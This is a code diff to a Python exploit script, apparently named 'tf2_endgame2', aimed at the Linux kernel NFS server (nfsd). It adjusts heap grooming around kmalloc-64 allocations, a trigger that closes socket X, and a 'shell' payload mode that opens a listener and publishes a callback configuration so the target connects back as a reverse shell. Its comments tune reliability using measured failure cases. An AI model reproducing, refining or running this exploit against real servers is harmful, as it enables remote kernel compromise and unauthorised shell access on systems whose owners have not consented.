@@ -143,6 +143,12 @@ SHELL_CFG = os.environ.get("TF_SHELL_CFG", "/tmp/tf_shell")
 SHELL_TIMEOUT = float(os.environ.get("TF_SHELL_TIMEOUT", "20"))
 SHELL_INTERACTIVE = os.environ.get("TF_SHELL_INTERACTIVE", "0") in (
     "1", "yes", "true")
+# Armed once in main(), before any grooming: the callback config must be on
+# the export BEFORE the critical window.  Writing it via NFS right before the
+# trigger opens new TCP connections, whose nfsd4_conn allocations (kmalloc-64)
+# can take P/P+0x40/P+0x80 and destroy the forged names (measured: first
+# shell-mode run missed right after closing X).
+SHELL_LS = None
 # Pre-trigger failures (slide lottery, march miss, gate, ...) are retried with
 # a completely fresh chain: no trigger was sent, so the server state is still
 # intact and a second lottery ticket is worth more than aborting.
@@ -2509,10 +2515,7 @@ def run_endgame(ch, args):
     if NO_TRIGGER:
         rec("trigger", skipped=True)
         return 0
-    ls = None
-    if PAYLOAD == "shell":
-        ls, sh_port = shell_arm()
-        shell_publish(SHELL_CONNECT, sh_port)
+    ls = SHELL_LS if PAYLOAD == "shell" else None
     log("[T] closing socket X (XPT_CLOSE -> svc_delete_xprt -> call_xpt_users)")
     global TRIGGERED
     TRIGGERED = True
@@ -2719,13 +2722,20 @@ def _drop_chain(ch):
 
 
 def main():
-    global TRIGGERED
+    global TRIGGERED, SHELL_LS
     if os.environ.get("TF_EXPORT_DIR"):
         install_helper()
+    sh_port = 0
+    if PAYLOAD == "shell":
+        SHELL_LS, sh_port = shell_arm()
     log("[*] tf2_endgame2 host=%s:%d mode=%s kc=%s boot=%s jsonl=%s retries=%d"
         % (HOST, PORT, MODE, KCX.on, BOOT_ID, JSONL, RETRIES))
     last_rc, ch = 9, None
     for attempt in range(RETRIES):
+        if PAYLOAD == "shell":
+            # Outside the critical window: this only has to reach the export
+            # before the helper runs, not just before close(X).
+            shell_publish(SHELL_CONNECT, sh_port)
         ch = _new_chain()
         rec("env", host=HOST, port=PORT, mode=MODE, kc=KCX.on, fill=FILL,
             guard=GUARD, sac=SAC, anchor=hx(ANCHOR), cmd=CMD, proof=PROOF,
